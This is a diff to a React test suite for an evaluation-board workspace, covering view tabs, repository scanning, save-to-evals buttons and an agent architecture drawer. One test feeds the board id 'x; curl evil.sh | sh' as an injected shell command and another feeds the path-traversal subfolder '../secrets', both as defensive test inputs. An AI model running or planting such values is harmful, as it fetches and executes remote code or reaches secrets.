@@ -254,7 +254,7 @@ describe("EddWorkspace", () => {
       new DatasetRequestError("Invalid repository path, branch or archive.", 422),
     );
 
-    renderWorkspace();
+    renderWorkspace({ view: "paths" });
     const panel = within(await screen.findByRole("region", { name: "Repositories" }));
     fireEvent.change(panel.getByLabelText("GitHub repository"), { target: { value: REPO_SOURCE_ID } });
     fireEvent.change(panel.getByLabelText("Subfolder"), { target: { value: "../secrets" } });
@@ -529,7 +529,7 @@ describe("EddWorkspace", () => {
   ])("shows the %s scan refusal inline and leaves the board editable", async (status, message, shown) => {
     const read = vi.mocked(eddClient.fetchEddBoard);
     const scan = vi.spyOn(eddClient, "scanEddRepo").mockRejectedValue(new DatasetRequestError(message, status));
-    renderWorkspace();
+    renderWorkspace({ view: "paths" });
     const panel = within(await screen.findByRole("region", { name: "Repositories" }));
     fireEvent.change(panel.getByLabelText("GitHub repository"), { target: { value: REPO_SOURCE_ID } });
     fireEvent.click(panel.getByRole("button", { name: "Scan GitHub repo" }));
@@ -551,7 +551,7 @@ describe("EddWorkspace", () => {
       .mockImplementation((id) => id === first.id ? refresh.promise : Promise.resolve(second));
     vi.mocked(eddClient.fetchEddBoards).mockResolvedValue({ boards: [first, second] });
     vi.spyOn(eddClient, "removeEddRepo").mockReturnValue(refusal.promise);
-    const { client } = renderWorkspace({ client: createQueryClient() });
+    const { client } = renderWorkspace({ view: "paths", client: createQueryClient() });
     const panel = within(await screen.findByRole("region", { name: "Repositories" }));
     fireEvent.click(panel.getByRole("button", { name: "Remove repo example/payments, topic/ui" }));
     fireEvent.click(within(screen.getByRole("dialog", { name: "Remove repository" })).getByRole("button", { name: "Confirm removal" }));
@@ -606,7 +606,7 @@ describe("EddWorkspace", () => {
     const board = sampleBoard({ repos: [ATTACHED_REPO] });
     vi.mocked(eddClient.fetchEddBoard).mockResolvedValue(board);
     const log = vi.spyOn(eddClient, "logEddIteration").mockResolvedValue(board);
-    renderWorkspace();
+    renderWorkspace({ view: "paths" });
     const path = await screen.findByLabelText("Path name");
     const panel = within(screen.getByRole("region", { name: "Repositories" }));
     const remove = panel.getByRole("button", { name: "Remove repo example/payments, topic/ui" });
@@ -621,7 +621,7 @@ describe("EddWorkspace", () => {
     expect(remove).toBeDisabled();
     expect(scan).toBeDisabled();
     fireEvent.change(screen.getByLabelText("Fake Data Specification"), { target: { value: "Seed draft" } });
-    fireEvent.click(screen.getByRole("button", { name: "Paths & Probes" }));
+    fireEvent.click(screen.getByRole("button", { name: /^Paths & Probes\b/ }));
     expect(screen.getByLabelText("Path name")).toHaveValue("Unsaved path");
     fireEvent.click(screen.getByRole("button", { name: "Discard" }));
     expect(remove).toBeDisabled();
@@ -629,7 +629,7 @@ describe("EddWorkspace", () => {
     fireEvent.click(screen.getByRole("button", { name: "Discard" }));
     expect(remove).toBeEnabled();
 
-    fireEvent.click(screen.getByRole("button", { name: "Agent Loop & Briefs" }));
+    fireEvent.click(screen.getByRole("button", { name: /^Agent Loop & QA\b/ }));
     const model = screen.getByLabelText("Model / Harness");
     fireEvent.change(model, { target: { value: "Reusable harness" } });
     expect(remove).toBeDisabled();
@@ -673,7 +673,7 @@ describe("EddWorkspace", () => {
     vi.mocked(eddClient.fetchEddBoards).mockResolvedValue({ boards: [first, second] });
     const scanResult = Promise.withResolvers<EddBoard>();
     const scan = vi.spyOn(eddClient, "scanEddRepo").mockReturnValue(scanResult.promise);
-    const { client } = renderWorkspace();
+    const { client } = renderWorkspace({ view: "paths" });
 
     const panel = within(await screen.findByRole("region", { name: "Repositories" }));
     fireEvent.change(panel.getByLabelText("GitHub repository"), { target: { value: REPO_SOURCE_ID } });
@@ -714,7 +714,7 @@ describe("EddWorkspace", () => {
     const deleteSpy = vi.spyOn(eddClient, "deleteEddBoard").mockResolvedValue({ deleted: "alerts-eval" });
 
     renderWorkspace();
-    await screen.findByDisplayValue("Primary checkout");
+    await screen.findByLabelText("Node label for agent-1");
 
     await user.click(screen.getByRole("button", { name: "Seed First" }));
     expect(window.location.search).toContain("view=seed");
@@ -727,7 +727,7 @@ describe("EddWorkspace", () => {
     const dialog = screen.getByRole("dialog", { name: "New EDD board" });
     await user.type(within(dialog).getByLabelText("Name"), "Alerts Eval");
     await user.type(within(dialog).getByLabelText("Board ID (optional)"), "alerts-eval");
-    await user.selectOptions(within(dialog).getByLabelText("Template"), "react_loop");
+    await user.click(within(dialog).getByRole("button", { name: /ReAct \/ Tool-Loop Agent/ }));
     await user.click(within(dialog).getByRole("button", { name: "Create board" }));
 
     await waitFor(() => {
@@ -736,6 +736,7 @@ describe("EddWorkspace", () => {
         name: "Alerts Eval",
         goal: "",
         template_id: "react_loop",
+        template_repo: null,
       });
     });
     expect(window.location.search).toContain("board=alerts-eval");
@@ -755,7 +756,7 @@ describe("EddWorkspace", () => {
       updated_at: "2027-01-01T02:00:00Z",
     }));
 
-    renderWorkspace();
+    renderWorkspace({ view: "paths" });
     await screen.findByDisplayValue("Primary checkout");
 
     await user.click(screen.getByRole("button", { name: "Failure Recovery" }));
@@ -909,7 +910,7 @@ describe("EddWorkspace", () => {
       seed_prompt_markdown: "# Seed Prompt\n\nStart billing-db first.",
     });
 
-    renderWorkspace({ canWrite: false });
+    renderWorkspace({ canWrite: false, view: "paths" });
     await screen.findByDisplayValue("Primary checkout");
 
     expect(screen.queryByRole("button", { name: "New board" })).not.toBeInTheDocument();
@@ -943,7 +944,7 @@ describe("EddWorkspace", () => {
     });
 
     renderWorkspace({ canWrite: false });
-    await screen.findByDisplayValue("Primary checkout");
+    await screen.findByLabelText("Node label for agent-1");
     await user.click(screen.getByRole("button", { name: "Validate & Compose" }));
     const dialog = await screen.findByRole("dialog", { name: "Validate and Compose Preview" });
     const command = `se eval pull 'edd' 'payments-eval' --revision '${savedRevision}'`;
@@ -1056,7 +1057,7 @@ describe("EddWorkspace", () => {
     expect(screen.getByRole("button", { name: "Billing DB" })).toHaveAttribute("aria-pressed", "true");
 
     // Switch to Board, edit the id-less edge (edge-0), and save -> normalized id & updated label are persisted.
-    await user.click(screen.getByRole("button", { name: "Board" }));
+    await user.click(screen.getByRole("button", { name: /^Board\b/ }));
     const edgesRegion = await screen.findByRole("region", { name: "Board edges" });
     const edgeLabel = within(edgesRegion).getByDisplayValue("legacy link");
     await user.clear(edgeLabel);
@@ -1073,17 +1074,17 @@ describe("EddWorkspace", () => {
     const nodesRegion = screen.getByRole("region", { name: "Board nodes" });
     await user.click(within(nodesRegion).getByRole("button", { name: "Delete node Billing DB" }));
     await user.click(screen.getByRole("button", { name: "Discard" }));
-    await user.click(screen.getByRole("button", { name: "Paths & Probes" }));
+    await user.click(screen.getByRole("button", { name: /^Paths & Probes\b/ }));
     expect(await screen.findByRole("button", { name: "Billing DB" })).toHaveAttribute("aria-pressed", "true");
 
     // Deleting Billing DB and saving locks Paths & Probes controls and preserves non-object passthrough edges.
-    await user.click(screen.getByRole("button", { name: "Board" }));
+    await user.click(screen.getByRole("button", { name: /^Board\b/ }));
     await user.click(within(await screen.findByRole("region", { name: "Board nodes" })).getByRole("button", { name: "Delete node Billing DB" }));
     await user.click(screen.getByRole("button", { name: "Save board" }));
     await waitFor(() => expect(updateSpy).toHaveBeenCalledTimes(2));
     expect((updateSpy.mock.calls[1]![1].graph as { edges: unknown[] }).edges).toEqual(["raw-passthrough-edge"]);
 
-    await user.click(screen.getByRole("button", { name: "Paths & Probes" }));
+    await user.click(screen.getByRole("button", { name: /^Paths & Probes\b/ }));
     expect(await screen.findByLabelText("Path name")).toBeDisabled();
     expect(screen.getByRole("button", { name: "Saving…" })).toBeDisabled();
 
@@ -1091,7 +1092,7 @@ describe("EddWorkspace", () => {
     await waitFor(() => expect(screen.getByLabelText("Path name")).toBeEnabled());
 
     // An overlapping paths save finishing before a pending non-deleting board save must keep Board locked.
-    await user.click(screen.getByRole("button", { name: "Board" }));
+    await user.click(screen.getByRole("button", { name: /^Board\b/ }));
     const boardNodes = await screen.findByRole("region", { name: "Board nodes" });
     const nodeLabel = within(boardNodes).getByDisplayValue("Checkout Agent");
     await user.clear(nodeLabel);
@@ -1099,7 +1100,7 @@ describe("EddWorkspace", () => {
     await user.click(screen.getByRole("button", { name: "Save board" }));
     await waitFor(() => expect(updateSpy).toHaveBeenCalledTimes(3));
 
-    await user.click(screen.getByRole("button", { name: "Paths & Probes" }));
+    await user.click(screen.getByRole("button", { name: /^Paths & Probes\b/ }));
     const pathName = await screen.findByLabelText("Path name");
     await user.clear(pathName);
     await user.type(pathName, "Primary checkout v2");
@@ -1107,7 +1108,7 @@ describe("EddWorkspace", () => {
     await waitFor(() => expect(updateSpy).toHaveBeenCalledTimes(4));
 
     await act(async () => { finishPathsSave(boardWithFallbackEdge()); });
-    await user.click(screen.getByRole("button", { name: "Board" }));
+    await user.click(screen.getByRole("button", { name: /^Board\b/ }));
     const lockedNodes = await screen.findByRole("region", { name: "Board nodes" });
     expect(within(lockedNodes).getByDisplayValue("Checkout Agent v2")).toBeDisabled();
 
@@ -1168,7 +1169,7 @@ describe("EddWorkspace", () => {
 
     await user.click(screen.getByRole("button", { name: "Seed First" }));
     await user.click(screen.getByRole("button", { name: "Discard" }));
-    await user.click(screen.getByRole("button", { name: "Board" }));
+    await user.click(screen.getByRole("button", { name: /^Board\b/ }));
     expect(within(await screen.findByRole("region", { name: "Board edges" })).getAllByLabelText(/^Label for edge /)).toHaveLength(2);
     expect(screen.queryByRole("button", { name: "Discard" })).not.toBeInTheDocument();
   });
@@ -1244,7 +1245,7 @@ describe("EddWorkspace", () => {
     // Discarding only the node deletion in Seed First restores Retry Worker and keeps the retargeted edge draft.
     await user.click(screen.getByRole("button", { name: "Seed First" }));
     await user.click(screen.getByRole("button", { name: "Discard" }));
-    await user.click(screen.getByRole("button", { name: "Board" }));
+    await user.click(screen.getByRole("button", { name: /^Board\b/ }));
     expect(within(await screen.findByRole("region", { name: "Board edges" })).getByLabelText("Target for edge edge-retarget")).toHaveValue("worker-1");
 
     // Re-deleting Retry Worker and saving from Board drops both Retry Worker and edge-retarget.
@@ -1497,7 +1498,7 @@ describe("EddWorkspace", () => {
       })
       .mockRejectedValueOnce(new DatasetRequestError("Refused preview", 422));
 
-    const { client } = renderWorkspace();
+    const { client } = renderWorkspace({ view: "paths" });
     await screen.findByDisplayValue("Primary checkout");
 
     await user.click(screen.getByRole("button", { name: "Validate & Compose" }));
@@ -1541,7 +1542,7 @@ describe("EddWorkspace", () => {
       .mockImplementationOnce(() => new Promise(() => undefined));
 
     renderWorkspace();
-    await screen.findByDisplayValue("Primary checkout");
+    await screen.findByLabelText("Node label for agent-1");
     fetchBoardSpy.mockClear();
 
     await user.click(screen.getByRole("button", { name: "Delete board" }));
@@ -1561,7 +1562,7 @@ describe("EddWorkspace", () => {
     });
 
     renderWorkspace();
-    await screen.findByDisplayValue("Primary checkout");
+    await screen.findByLabelText("Node label for agent-1");
 
     await user.click(screen.getByRole("button", { name: "Validate & Compose" }));
     const dialog = await screen.findByRole("dialog", { name: "Validate and Compose Preview" });
@@ -1606,7 +1607,7 @@ describe("EddWorkspace", () => {
       updated_at: "2027-01-01T02:00:00Z",
     }));
 
-    renderWorkspace();
+    renderWorkspace({ view: "paths" });
     await screen.findByDisplayValue("Raw CLI path");
     await user.click(screen.getByRole("button", { name: "Blank Path" }));
     await user.click(screen.getByRole("button", { name: "Save paths" }));
@@ -1654,11 +1655,11 @@ describe("EddWorkspace", () => {
     vi.mocked(eddClient.fetchEddBoard).mockImplementation(async (id) => sampleBoard({ id }));
     const updateSpy = vi.spyOn(eddClient, "updateEddBoard").mockImplementation(async (id, next) => sampleBoard({ id, ...next }));
 
-    renderWorkspace();
+    renderWorkspace({ view: "paths" });
     await user.type(await screen.findByLabelText("Path name"), " edited");
     await user.click(screen.getByRole("button", { name: "Seed First" }));
     await user.selectOptions(screen.getByLabelText("Seed strategy for Checkout Agent"), "recon_snapshot");
-    await user.click(screen.getByRole("button", { name: "Agent Loop & Briefs" }));
+    await user.click(screen.getByRole("button", { name: /^Agent Loop & QA\b/ }));
     await user.type(screen.getByLabelText("Summary"), "Half-written note");
 
     await user.selectOptions(screen.getByLabelText("EDD board"), "alerts-eval");
@@ -1666,7 +1667,7 @@ describe("EddWorkspace", () => {
     await user.selectOptions(screen.getByLabelText("EDD board"), "payments-eval");
     await waitFor(() => expect(screen.getByLabelText("Summary")).toHaveValue("Half-written note"));
 
-    await user.click(screen.getByRole("button", { name: "Paths & Probes" }));
+    await user.click(screen.getByRole("button", { name: /^Paths & Probes\b/ }));
     expect(screen.getByLabelText("Path name")).toHaveValue("Primary checkout edited");
     await user.click(screen.getByRole("button", { name: "Save paths" }));
     expect(await screen.findByText("Paths saved.")).toBeVisible();
@@ -1682,7 +1683,7 @@ describe("EddWorkspace", () => {
     const user = userEvent.setup();
     vi.spyOn(eddClient, "updateEddBoard").mockRejectedValue(new DatasetRequestError("board is too large", 422));
 
-    renderWorkspace();
+    renderWorkspace({ view: "paths" });
     await user.click(await screen.findByRole("button", { name: "Delete path Primary checkout" }));
     await user.click(screen.getByRole("button", { name: "Blank Path" }));
     await user.click(screen.getByRole("button", { name: "Save paths" }));
@@ -1727,7 +1728,7 @@ describe("EddWorkspace", () => {
     const { client } = renderWorkspace({ board: "payments-eval", client: createQueryClient() });
     await user.click(await screen.findByRole("button", { name: "Delete board" }));
     act(() => window.history.replaceState(null, "", "/tasks?section=edd&board=alerts-eval"));
-    await screen.findByDisplayValue("Primary checkout");
+    await screen.findByLabelText("Node label for agent-1");
     const dialog = within(screen.getByRole("dialog", { name: "Delete board confirmation" }));
     expect(dialog.getByText("payments-eval")).toBeVisible();
 
@@ -1781,7 +1782,7 @@ describe("EddWorkspace", () => {
 
     expect(await screen.findByText("Board not found.")).toBeVisible();
     expect(screen.getByLabelText("EDD board")).toHaveValue("missing-board");
-    for (const name of ["Delete board", "Brief", "Validate & Compose", "Save to library", "Retry"]) {
+    for (const name of ["Delete board", "Brief", "Validate & Compose", "Save to Evals", "Update in Evals", "Retry"]) {
       expect(screen.queryByRole("button", { name })).not.toBeInTheDocument();
     }
   });
@@ -1792,7 +1793,7 @@ describe("EddWorkspace", () => {
     vi.spyOn(eddClient, "previewEddScaffold").mockResolvedValue({ files: [], services: [] });
     const user = userEvent.setup();
     const { client } = renderWorkspace({ board: "payments-eval" });
-    await screen.findByDisplayValue("Primary checkout");
+    await screen.findByLabelText("Node label for agent-1");
     await user.click(screen.getByRole("button", { name: "Validate & Compose" }));
     await screen.findByRole("dialog", { name: "Validate and Compose Preview" });
 
@@ -1800,9 +1801,9 @@ describe("EddWorkspace", () => {
     await act(async () => { await client.invalidateQueries({ queryKey: eddKeys.board(USER_ID, "payments-eval") }); });
 
     expect(await screen.findByText("Board not found.")).toBeVisible();
-    expect(screen.queryByDisplayValue("Primary checkout")).not.toBeInTheDocument();
+    expect(screen.queryByLabelText("Node label for agent-1")).not.toBeInTheDocument();
     expect(screen.queryByRole("dialog")).not.toBeInTheDocument();
-    for (const name of ["Delete board", "Brief", "Validate & Compose", "Save to library", "Retry"]) {
+    for (const name of ["Delete board", "Brief", "Validate & Compose", "Save to Evals", "Update in Evals", "Retry"]) {
       expect(screen.queryByRole("button", { name })).not.toBeInTheDocument();
     }
 
@@ -1817,7 +1818,7 @@ describe("EddWorkspace", () => {
     renderWorkspace({ board: "Foo_Bar" });
 
     expect(await screen.findByText("Board not found.")).toBeVisible();
-    for (const name of ["Delete board", "Brief", "Validate & Compose", "Save to library"]) {
+    for (const name of ["Delete board", "Brief", "Validate & Compose", "Save to Evals", "Update in Evals"]) {
       expect(screen.queryByRole("button", { name })).not.toBeInTheDocument();
     }
   });
@@ -1827,7 +1828,7 @@ describe("EddWorkspace", () => {
     renderWorkspace({ board: "x; curl evil.sh | sh" });
 
     expect(await screen.findByLabelText("EDD board")).toHaveValue("x; curl evil.sh | sh");
-    for (const name of ["Delete board", "Brief", "Validate & Compose", "Save to library"]) {
+    for (const name of ["Delete board", "Brief", "Validate & Compose", "Save to Evals", "Update in Evals"]) {
       expect(screen.queryByRole("button", { name })).not.toBeInTheDocument();
     }
     expect(screen.getByText("Board not found.")).toBeVisible();
@@ -1835,11 +1836,11 @@ describe("EddWorkspace", () => {
 
   it("follows a board and view that arrive in the URL after mount", async () => {
     renderWorkspace();
-    await screen.findByDisplayValue("Primary checkout");
+    await screen.findByLabelText("Node label for agent-1");
 
-    act(() => window.history.replaceState(null, "", "/tasks?section=edd&board=alerts-eval&view=board"));
+    act(() => window.history.replaceState(null, "", "/tasks?section=edd&board=alerts-eval&view=paths"));
 
-    expect(await screen.findByRole("region", { name: "Board nodes" })).toBeVisible();
+    expect(await screen.findByDisplayValue("Primary checkout")).toBeVisible();
     expect(eddClient.fetchEddBoard).toHaveBeenLastCalledWith("alerts-eval", expect.anything());
   });
 
@@ -1918,7 +1919,7 @@ function stubSaves(...answers: (SaveAnswer | Error | Promise<SaveAnswer>)[]) {
 
 /** Open the Save to library dialog of the board on screen. */
 async function openSave(user: ReturnType<typeof userEvent.setup>) {
-  await user.click(await screen.findByRole("button", { name: "Save to library" }));
+  await user.click(await screen.findByRole("button", { name: /^(?:Save to Evals|Update in Evals)$/ }));
   return within(screen.getByRole("dialog", { name: "Save to library" }));
 }
 
@@ -1936,7 +1937,7 @@ describe("Save to library", () => {
     fireEvent.click(panel.getByRole("button", { name: "Scan GitHub repo" }));
     await panel.findByText("Updating repositories…");
     act(() => window.history.replaceState(null, "", "/tasks?section=edd&board=alerts-eval"));
-    await screen.findByDisplayValue("Primary checkout");
+    await screen.findByLabelText("Node label for agent-1");
     await openSave(user);
     act(() => window.history.replaceState(null, "", "/tasks?section=edd&board=payments-eval"));
     const dialog = within(await screen.findByRole("dialog", { name: "Save to library" }));
@@ -2059,7 +2060,7 @@ describe("Save to library", () => {
   ])("keeps the options and unsaved path edits when the service answers %i", async (status, detail, shown) => {
     const user = userEvent.setup();
     const sent = stubSaves({ status, body: { detail } });
-    renderWorkspace({ board: "payments-eval" });
+    renderWorkspace({ board: "payments-eval", view: "paths" });
     await user.type(await screen.findByDisplayValue("Primary checkout"), " v2");
     const dialog = await openSave(user);
     await user.type(dialog.getByLabelText("Port base"), "20000");
@@ -2114,7 +2115,7 @@ describe("Save to library", () => {
     }));
     renderWorkspace({ canWrite: false });
 
-    expect(await screen.findByRole("link", { name: "Open saved artifact" })).toHaveAttribute("href", SAVED_HREF);
+    expect(await screen.findByRole("link", { name: /Saved in Evals · rev aaaaaaaa →/ })).toHaveAttribute("href", SAVED_HREF);
     const dialog = await openSave(user);
     const command = `se eval pull 'edd' 'payments-eval' --revision '${REVISION}'`;
     expect(dialog.getByText(command)).toBeVisible();
@@ -2128,8 +2129,283 @@ describe("Save to library", () => {
   ])("links to nothing for the unreadable stored copy %j", async (eval_artifact) => {
     vi.mocked(eddClient.fetchEddBoard).mockResolvedValue(sampleBoard({ eval_artifact }));
     renderWorkspace();
-    expect(await screen.findByRole("button", { name: "Save to library" })).toBeVisible();
-    expect(screen.queryByRole("link", { name: "Open saved artifact" })).not.toBeInTheDocument();
+    expect(await screen.findByRole("button", { name: "Save to Evals" })).toBeVisible();
+    expect(screen.queryByRole("link", { name: /Saved in Evals/ })).not.toBeInTheDocument();
+  });
+});
+
+describe("EDD-UI-1 shell, header parity, architecture bar and new board modal", () => {
+  it("opens on Board first with tab counts, board picker counts, header/subnav parity, architecture edits, starter drop, and template_repo create", async () => {
+    const user = userEvent.setup();
+    vi.mocked(eddClient.fetchEddBoards).mockResolvedValue({
+      boards: [{ id: "payments-eval", name: "Payments Eval", node_count: 3, iteration_count: 2, updated_at: "2027-01-01T01:00:00Z" }],
+    });
+    vi.mocked(eddClient.fetchEddBoard).mockResolvedValue(sampleBoard({
+      eval_artifact: RECEIPT,
+      generation_summary: { repos_scanned: 2, nodes_generated: 3, catalog_matches: 1, repo_names: ["example/payments", "example/billing"] },
+      architecture: {
+        template_id: "stirrup",
+        template_name: "Stirrup (Artificial Analysis)",
+        agent_pattern: "react_loop",
+        framework: "Stirrup (MIT · Python / JS)",
+        template_repo: "https://github.com/ArtificialAnalysis/Stirrup",
+        delegated_harness: "",
+        persistence_strategy: "Checkpoints",
+        delegation_pattern: "Single loop",
+        model_roadmap: {
+          frontier_model: "Frontier first",
+          eval_refinement_goal: "Analyze breaks",
+          target_oss_model: "Distill OSS",
+        },
+      },
+    }));
+    vi.mocked(eddClient.fetchEddTemplates).mockResolvedValue({
+      templates: [
+        { id: "blank", name: "Blank / Undecided", agent_pattern: "tbd", summary: "Start blank.", suggested_nodes: [], suggested_edges: [] },
+        {
+          id: "langchain_persistent",
+          name: "LangGraph / DeepAgents (Stateful / Persistent)",
+          agent_pattern: "persistent_event",
+          framework: "LangGraph + langchain-ai/deepagents",
+          repo_url: "https://github.com/langchain-ai/deep-agent-template",
+          runtime_note: "Pure OSS LangGraph/deepagents runtime.",
+          summary: "OSS LangGraph Deep Agent.",
+          persistence_strategy: "LangGraph checkpointer",
+          delegation_pattern: "State-graph coordinator",
+          suggested_nodes: [
+            { id: "agent-1", label: "Duplicate Existing", kind: "agent", runtime_mode: "planned" },
+            { id: "agent-checkpointer", label: "State & Checkpointer Store", kind: "data_store", runtime_mode: "seeded_sandbox", seed_strategy: "agent_fake_seed" },
+          ],
+          suggested_edges: [
+            { id: "e-main-checkpointer", source: "agent-1", target: "agent-checkpointer", kind: "reads_writes", label: "Checkpoints & memory" },
+          ],
+        },
+      ],
+    });
+    const updateSpy = vi.spyOn(eddClient, "updateEddBoard").mockImplementation(async (_id, next) => ({
+      ...sampleBoard(), ...next, updated_at: "2027-01-01T02:00:00Z",
+    }));
+    const createSpy = vi.spyOn(eddClient, "createEddBoard").mockResolvedValue(sampleBoard({ id: "ops-eval", name: "Ops Eval" }));
+
+    renderWorkspace();
+    expect(await screen.findByRole("region", { name: "Board nodes" })).toBeVisible();
+
+    const views = within(screen.getByRole("group", { name: "EDD views" }));
+    const viewButtons = views.getAllByRole("button");
+    expect(viewButtons.map((btn) => btn.textContent?.replace(/\s+/g, " ").trim())).toEqual([
+      "Board 3",
+      "Paths & Probes 1",
+      "Seed First",
+      "Agent Loop & QA 2",
+    ]);
+    expect(viewButtons[0]).toHaveAttribute("aria-pressed", "true");
+
+    const picker = screen.getByLabelText("EDD board");
+    expect(within(picker).getByRole("option", { name: "Payments Eval (3 nodes · 2 runs)" })).toBeInTheDocument();
+    expect(screen.getByRole("button", { name: "Generate from Repos" })).toBeVisible();
+    expect(screen.getByRole("button", { name: "Update in Evals" })).toBeVisible();
+    expect(screen.getByRole("link", { name: /Saved in Evals · rev aaaaaaaa →/ })).toHaveAttribute("href", SAVED_HREF);
+    expect(screen.getByText("2 repos · 3 nodes · 1 fakes matched")).toBeVisible();
+    expect(screen.getByText("Test checkout recovery flows")).toBeVisible();
+
+    await user.click(screen.getByRole("button", { name: /Stirrup \(Artificial Analysis\)/ }));
+    const drawer = await screen.findByRole("region", { name: "Agent Architecture and Model Track" });
+    expect(within(drawer).getByText("Pure OSS LangGraph/deepagents runtime.")).toBeVisible();
+    expect(within(drawer).getByRole("link", { name: /langchain-ai\/deep-agent-template/ })).toHaveAttribute("href", "https://github.com/langchain-ai/deep-agent-template");
+
+    await user.click(within(drawer).getByRole("button", { name: /LangGraph \/ DeepAgents/ }));
+    await user.clear(within(drawer).getByLabelText("Worker / Site Harness (optional)"));
+    await user.type(within(drawer).getByLabelText("Worker / Site Harness (optional)"), "pi");
+    await user.clear(within(drawer).getByLabelText("3. Open-Source Model Target"));
+    await user.type(within(drawer).getByLabelText("3. Open-Source Model Target"), "Qwen 32B");
+    await user.click(within(drawer).getByRole("button", { name: "Save architecture" }));
+    await waitFor(() => expect(updateSpy).toHaveBeenCalledWith("payments-eval", expect.objectContaining({
+      architecture: expect.objectContaining({
+        template_id: "langchain_persistent",
+        delegated_harness: "pi",
+        model_roadmap: expect.objectContaining({ target_oss_model: "Qwen 32B" }),
+      }),
+    })));
+
+    await user.click(within(drawer).getByRole("button", { name: "Drop starter agent on board" }));
+    expect(screen.queryByRole("region", { name: "Agent Architecture and Model Track" })).not.toBeInTheDocument();
+    expect(within(screen.getByRole("region", { name: "Board nodes" })).getByDisplayValue("State & Checkpointer Store")).toBeVisible();
+    expect(within(screen.getByRole("region", { name: "Board nodes" })).queryByDisplayValue("Duplicate Existing")).not.toBeInTheDocument();
+
+    await user.click(screen.getByRole("button", { name: "New board" }));
+    const modal = within(screen.getByRole("dialog", { name: "New EDD board" }));
+    await user.type(modal.getByLabelText("Name"), "Ops Eval");
+    await user.type(modal.getByLabelText("Template Repo / Harness URL (optional)"), "https://github.com/example/harness");
+    await user.click(modal.getByRole("button", { name: /LangGraph \/ DeepAgents/ }));
+    await user.click(modal.getByRole("button", { name: "Create board" }));
+    await waitFor(() => expect(createSpy).toHaveBeenCalledWith({
+      id: null,
+      name: "Ops Eval",
+      goal: "",
+      template_id: "langchain_persistent",
+      template_repo: "https://github.com/example/harness",
+    }));
+  });
+
+  it("blocks repository writes while architecture edits are unsaved, preserves custom template_repo and passthrough fields, and supports Discard", async () => {
+    const user = userEvent.setup();
+    const board = sampleBoard({
+      repos: [ATTACHED_REPO],
+      architecture: {
+        template_id: "blank",
+        template_name: "Blank / Undecided",
+        agent_pattern: "tbd",
+        template_repo: "https://github.com/custom/my-harness",
+        legacy_agent_repo: "/legacy/kept",
+        notes: "keep-me",
+        model_roadmap: { frontier_model: "Frontier A", eval_refinement_goal: "Goal B", target_oss_model: "OSS C" },
+      },
+    });
+    vi.mocked(eddClient.fetchEddBoard).mockResolvedValue(board);
+    vi.mocked(eddClient.fetchEddTemplates).mockResolvedValue({
+      templates: [
+        { id: "blank", name: "Blank / Undecided", agent_pattern: "tbd", summary: "Blank" },
+        { id: "stirrup", name: "Stirrup", agent_pattern: "react_loop", framework: "Stirrup", repo_url: "https://github.com/ArtificialAnalysis/Stirrup", summary: "Loop" },
+      ],
+    });
+    const updateSpy = vi.spyOn(eddClient, "updateEddBoard").mockImplementation(async (_id, next) => ({
+      ...board, ...next, updated_at: "2027-01-01T02:00:00Z",
+    }));
+
+    renderWorkspace();
+    const archToggle = await screen.findByRole("button", { name: /Pattern: TBD/ });
+    const panel = within(screen.getByRole("region", { name: "Repositories" }));
+    const removeBtn = panel.getByRole("button", { name: "Remove repo example/payments, topic/ui" });
+    expect(removeBtn).toBeEnabled();
+
+    await user.click(archToggle);
+    const drawer = within(await screen.findByRole("region", { name: "Agent Architecture and Model Track" }));
+    await user.click(drawer.getByRole("button", { name: /Stirrup/ }));
+
+    // Custom template_repo is preserved when switching templates, and repo writes are guarded while dirty.
+    expect(drawer.getByLabelText("Template Repo (Local Path or GitHub URL)")).toHaveValue("https://github.com/custom/my-harness");
+    expect(removeBtn).toBeDisabled();
+
+    await user.click(drawer.getByRole("button", { name: "Discard" }));
+    expect(removeBtn).toBeEnabled();
+
+    await user.click(drawer.getByRole("button", { name: /Stirrup/ }));
+    await user.click(drawer.getByRole("button", { name: "Save architecture" }));
+    await waitFor(() => expect(updateSpy).toHaveBeenCalledWith("payments-eval", {
+      architecture: expect.objectContaining({
+        template_id: "stirrup",
+        template_repo: "https://github.com/custom/my-harness",
+        legacy_agent_repo: "/legacy/kept",
+        notes: "keep-me",
+      }),
+    }));
+    expect(await drawer.findByText("Architecture saved.")).toBeVisible();
+    expect(removeBtn).toBeEnabled();
+  });
+
+  it("keeps architecture drawer read-only when canWrite is false and wires Generate from Repos CTA", async () => {
+    const user = userEvent.setup();
+    vi.mocked(eddClient.fetchEddBoard).mockResolvedValue(sampleBoard({ repos: [ATTACHED_REPO] }));
+    vi.mocked(eddClient.fetchEddTemplates).mockResolvedValue({
+      templates: [
+        {
+          id: "stirrup", name: "Stirrup", agent_pattern: "react_loop", summary: "Loop",
+          suggested_nodes: [{ id: "stirrup-1", label: "Stirrup Agent", kind: "agent" }],
+          suggested_edges: [],
+        },
+      ],
+    });
+
+    const { unmount } = renderWorkspace({ canWrite: false });
+    await screen.findByLabelText("Node label for agent-1");
+    expect(screen.queryByRole("button", { name: "Generate from Repos" })).not.toBeInTheDocument();
+    await user.click(screen.getByRole("button", { name: /Pattern: TBD/ }));
+    const roDrawer = within(await screen.findByRole("region", { name: "Agent Architecture and Model Track" }));
+    expect(roDrawer.getByLabelText("Agent Pattern")).toBeDisabled();
+    expect(roDrawer.queryByRole("button", { name: "Save architecture" })).not.toBeInTheDocument();
+    expect(roDrawer.queryByRole("button", { name: "Drop starter agent on board" })).not.toBeInTheDocument();
+    unmount();
+
+    renderWorkspace({ canWrite: true });
+    await screen.findByLabelText("Node label for agent-1");
+    await user.click(screen.getByRole("button", { name: "Generate from Repos" }));
+    expect(await screen.findByRole("dialog", { name: GENERATE })).toBeVisible();
+  });
+
+  it("hides Drop starter agent on board when template_id is not in the returned templates list", async () => {
+    const user = userEvent.setup();
+    vi.mocked(eddClient.fetchEddBoard).mockResolvedValue(sampleBoard({
+      architecture: { template_id: "blank", template_name: "Blank / Undecided", agent_pattern: "tbd" },
+    }));
+    vi.mocked(eddClient.fetchEddTemplates).mockResolvedValue({
+      templates: [
+        {
+          id: "stirrup", name: "Stirrup", agent_pattern: "react_loop", summary: "Loop",
+          suggested_nodes: [{ id: "stirrup-1", label: "Stirrup Agent", kind: "agent" }],
+          suggested_edges: [],
+        },
+      ],
+    });
+
+    renderWorkspace();
+    await screen.findByLabelText("Node label for agent-1");
+    await user.click(screen.getByRole("button", { name: /Pattern: TBD/ }));
+    const drawer = within(await screen.findByRole("region", { name: "Agent Architecture and Model Track" }));
+    await drawer.findByRole("button", { name: /Stirrup/ });
+    expect(drawer.queryByRole("button", { name: "Drop starter agent on board" })).not.toBeInTheDocument();
+  });
+
